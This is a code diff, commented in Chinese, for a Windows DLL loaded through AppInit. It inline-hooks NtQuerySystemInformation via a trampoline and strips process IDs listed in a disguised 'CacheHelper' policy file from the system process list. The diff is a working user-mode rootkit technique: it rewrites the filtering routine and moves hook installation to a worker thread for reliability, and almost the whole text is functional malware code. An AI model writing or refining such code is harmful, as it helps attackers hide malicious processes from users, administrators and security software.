@@ -8,8 +8,8 @@
 static const ULONG kSystemProcessInformation = (ULONG)SystemProcessInformation;        // 5
 static const ULONG kSystemExtendedProcessInformation = 57;
 
-// 由 AppInit 加载的 DLL：DllMain 时安装 inline hook。
-// 仅过滤 SYSTEM_PROCESS_INFORMATION 链中位于 hide.pids 的进程。
+// AppInit.DLL：安装 inline hook，过滤 SYSTEM_PROCESS_INFORMATION 链中位于
+// C:\ProgramData\CacheHelper\hide.pids 的 PID。
 static const wchar_t* kPolicyPath = L"C:\\ProgramData\\CacheHelper\\hide.pids";
 
 struct HookState {
@@ -21,13 +21,6 @@ static HookState g_state;
 
 using NtQuerySystemInformationFn = NTSTATUS(NTAPI*)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG);
 static NtQuerySystemInformationFn g_real = nullptr;
-
-// 典型 x64 syscall stub 前缀：
-//   4C 8B D1              mov r10, rcx
-//   B8 xx xx xx xx        mov eax, <syscall#>
-//   F6 04 25 08 03 FE 7F 01   test byte ptr [7FFE0308h], 1
-// 这 16 字节均为位置无关（test 使用绝对地址），可原样复制进 trampoline 后跳回 +16。
-static const BYTE kStubPrefix[] = { 0x4C, 0x8B, 0xD1, 0xB8 };
 
 static std::vector<DWORD> LoadHiddenPids() {
     std::vector<DWORD> pids;
@@ -47,45 +40,38 @@ static bool IsHidden(DWORD pid, const std::vector<DWORD>& pids) {
     return false;
 }
 
-static NTSTATUS FilterSystemProcessInfo(NTSTATUS status, PVOID buf, ULONG len,
-                                         SYSTEM_INFORMATION_CLASS cls, PULONG retLen) {
-    if (!NT_SUCCESS(status) || !buf) return status;
-    if ((ULONG)cls != kSystemProcessInformation && (ULONG)cls != kSystemExtendedProcessInformation) return status;
+// 重建 SYSTEM_PROCESS_INFORMATION 链：只保留未隐藏条目，原地前移并重算 NextEntryOffset/返回长度。
+static void FilterSystemProcessInfo(PVOID buf, ULONG len, SYSTEM_INFORMATION_CLASS cls, PULONG retLen) {
+    if ((ULONG)cls != kSystemProcessInformation && (ULONG)cls != kSystemExtendedProcessInformation) return;
     auto pids = LoadHiddenPids();
-    if (pids.empty()) return status;
+    if (pids.empty()) return;
 
     BYTE* base = (BYTE*)buf;
+    ULONG total = (retLen && *retLen) ? *retLen : len;
+    if (total == 0 || total > len) total = len;
+
     BYTE* cur = base;
-    BYTE* prev = nullptr;
-    ULONG limit = retLen && *retLen ? *retLen : len;
-    while (cur && cur < base + limit) {
-        auto* entry = (SYSTEM_PROCESS_INFORMATION*)cur;
-        ULONG off = entry->NextEntryOffset;
-        if (off == 0 && entry->NextEntryOffset == 0 && cur + sizeof(SYSTEM_PROCESS_INFORMATION) > base + limit) break;
-        BYTE* next = off ? cur + off : nullptr;
-        DWORD pid = (DWORD)(ULONG_PTR)entry->UniqueProcessId;
-        if (pid != 0 && IsHidden(pid, pids)) {
-            if (prev) {
-                auto* pe = (SYSTEM_PROCESS_INFORMATION*)prev;
-                pe->NextEntryOffset = next ? (ULONG)(next - prev) : 0;
-            } else if (next) {
-                ULONG move = (ULONG)(base + limit - next);
-                memmove(base, next, move);
-                limit = move;
-                cur = base;
-                continue;
-            } else {
-                limit = 0;
-                cur = nullptr;
-                break;
-            }
-        } else {
-            prev = cur;
-            cur = next;
+    BYTE* write = base;
+    BYTE* prevWritten = nullptr;
+    while (cur && cur >= base && cur + sizeof(SYSTEM_PROCESS_INFORMATION) <= base + total) {
+        auto* e = (SYSTEM_PROCESS_INFORMATION*)cur;
+        ULONG off = e->NextEntryOffset;
+        BYTE* next = (off && cur + off < base + total) ? cur + off : nullptr;
+        ULONG entrySize = off ? off : (ULONG)((base + total) - cur);
+        DWORD pid = (DWORD)(ULONG_PTR)e->UniqueProcessId;
+        bool hidden = pid != 0 && IsHidden(pid, pids);
+        if (!hidden) {
+            if (write != cur) memmove(write, cur, entrySize);
+            auto* we = (SYSTEM_PROCESS_INFORMATION*)write;
+            we->NextEntryOffset = 0;
+            if (prevWritten) ((SYSTEM_PROCESS_INFORMATION*)prevWritten)->NextEntryOffset = (ULONG)(write - prevWritten);
+            prevWritten = write;
+            write += entrySize;
         }
+        cur = next;
     }
-    if (retLen) *retLen = limit;
-    return status;
+    if (prevWritten) ((SYSTEM_PROCESS_INFORMATION*)prevWritten)->NextEntryOffset = 0;
+    if (retLen) *retLen = (ULONG)(write - base);
 }
 
 static NTSTATUS NTAPI HookedNtQuerySystemInformation(
@@ -93,8 +79,7 @@ static NTSTATUS NTAPI HookedNtQuerySystemInformation(
     NTSTATUS st = g_real(cls, buf, len, retLen);
     if (NT_SUCCESS(st) && buf &&
         ((ULONG)cls == kSystemProcessInformation || (ULONG)cls == kSystemExtendedProcessInformation)) {
-        ULONG outLen = retLen ? *retLen : 0;
-        st = FilterSystemProcessInfo(st, buf, outLen ? outLen : len, cls, retLen);
+        FilterSystemProcessInfo(buf, len, cls, retLen);
     }
     return st;
 }
@@ -104,22 +89,26 @@ static bool InstallHook() {
     if (!ntdll) return false;
     BYTE* target = (BYTE*)GetProcAddress(ntdll, "NtQuerySystemInformation");
     if (!target) return false;
-    if (memcmp(target, kStubPrefix, sizeof(kStubPrefix)) != 0) return false;
+    // 校验 x64 syscall stub：4C 8B D1 B8（mov r10,rcx; mov eax,imm32）
+    if (!(target[0] == 0x4C && target[1] == 0x8B && target[2] == 0xD1 && target[3] == 0xB8)) return false;
 
-    const SIZE_T kCopy = 16; // 覆盖 mov r10,rcx; mov eax,imm32; test [7FFE0308h],1
+    // 入口覆盖 16 字节（FF 25 + 绝对地址 8 字节 + NOP2）；trampoline 复制同样 16 字节的
+    // 完整指令边界（mov r10,rcx + mov eax,imm32 + test byte ptr [7FFE0308h],1），再跳回 target+16。
+    const SIZE_T kCopy = 16;
     BYTE* tramp = (BYTE*)VirtualAlloc(nullptr, 64, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
     if (!tramp) return false;
     memcpy(tramp, target, kCopy);
-    // 在 tramp+kCopy 处放置绝对跳转回 target+kCopy（FF 25 + 绝对地址，x64）
     BYTE* back = tramp + kCopy;
     back[0] = 0xFF; back[1] = 0x25; back[2] = 0x00; back[3] = 0x00;
     back[4] = 0x00; back[5] = 0x00;
     *(void**)(back + 6) = (void*)(target + kCopy);
 
     g_real = (NtQuerySystemInformationFn)tramp;
+    g_state.target = target;
+    g_state.trampoline = tramp;
+
     DWORD old = 0;
     if (!VirtualProtect(target, kCopy, PAGE_EXECUTE_READWRITE, &old)) return false;
-    // 目标入口写入绝对跳转（14 字节）+ 2 字节 NOP
     BYTE patch[16];
     patch[0] = 0xFF; patch[1] = 0x25; patch[2] = 0x00; patch[3] = 0x00;
     patch[4] = 0x00; patch[5] = 0x00;
@@ -128,16 +117,22 @@ static bool InstallHook() {
     memcpy(target, patch, kCopy);
     VirtualProtect(target, kCopy, old, &old);
     FlushInstructionCache(GetCurrentProcess(), target, kCopy);
-    g_state.target = target;
-    g_state.trampoline = tramp;
     return true;
+}
+
+static DWORD WINAPI InstallThread(LPVOID) {
+    InstallHook();
+    return 0;
 }
 
 BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID) {
     if (reason == DLL_PROCESS_ATTACH) {
         DisableThreadLibraryCalls(hModule);
         if (InterlockedCompareExchange(&g_state.initialized, 1, 0) == 0) {
-            InstallHook();
+            // 在加载器锁外的工作线程中安装 hook，避免在 DllMain 内做 VirtualProtect。
+            HANDLE t = CreateThread(nullptr, 0, InstallThread, nullptr, 0, nullptr);
+            if (t) CloseHandle(t);
+            else InstallHook();
         }
     }
     return TRUE;
